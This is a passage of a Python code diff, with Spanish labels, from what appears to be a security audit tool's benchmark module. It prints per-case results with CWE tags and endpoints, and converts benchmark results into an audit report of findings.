+                f"{stats.get('effective', 0):<12} {stats.get('failed', 0):<10} "
+                f"{stats.get('compliance_rate', 0.0):.1f}%"
+            )
+        print("-" * 78)
+        print(" DETALLE DE CASOS EVALUADOS:")
+        for r in summary.results:
+            icon = "✅" if r.overall_status == STATUS_CONTROL_EFECTIVO else ("❌" if r.overall_status == STATUS_CONTROL_FALLIDO else "⚠️")
+            cwe_tag = f"[{r.cwe}]" if r.cwe else ""
+            print(f"\n {icon} [{r.overall_status}] (L{r.validation_level}) {r.case_id} {cwe_tag}")
+            print(f"    Nombre    : {r.name}")
+            print(f"    Endpoint  : {r.endpoint}")
+            print(f"    Regla QA  : {r.rule_to_verify}")
+            print(f"    Intentos  : {r.attempts_used}/{r.iteration_limit}")
+            if r.overall_status == STATUS_CONTROL_FALLIDO:
+                print(f"    Defecto   : {r.summary_evidence}")
+            else:
+                print(f"    Evidencia : {r.summary_evidence}")
+        print("=" * 78 + "\n")
+
+    def to_audit_report(self, summary: BenchmarkSummary):
+        """
+        Convierte los resultados del benchmark a un objeto AuditReport de Módulo 5
+        para permitir exportación HTML y JSON unificados con el resto del agente.
+        """
+        from ..orchestrator.scenarios import ScenarioResult, Finding
+        from ..orchestrator.report_builder import AuditReport
+
+        scenario_results = []
+        for r in summary.results:
+            sc_res = ScenarioResult(scenario_id=r.case_id, name=f"[L{r.validation_level}] {r.name}")
+            f_dict = r.to_finding()
+            finding = Finding(
+                check_id=f_dict["check_id"],
+                title=f_dict["title"],
+                severity=f_dict["severity"],
+                category=f_dict["category"],
+                status=f_dict["status"],
+                description=f_dict["description"],
+                evidence=f_dict["evidence"],
+                recommendation=f_dict["recommendation"],
+                cwe=f_dict["cwe"],
+                target=f_dict["target"],
+            )
+            sc_res.add(finding)
+            scenario_results.append(sc_res)
+
         return AuditReport(target=self.base_url, scenario_results=scenario_results)
+
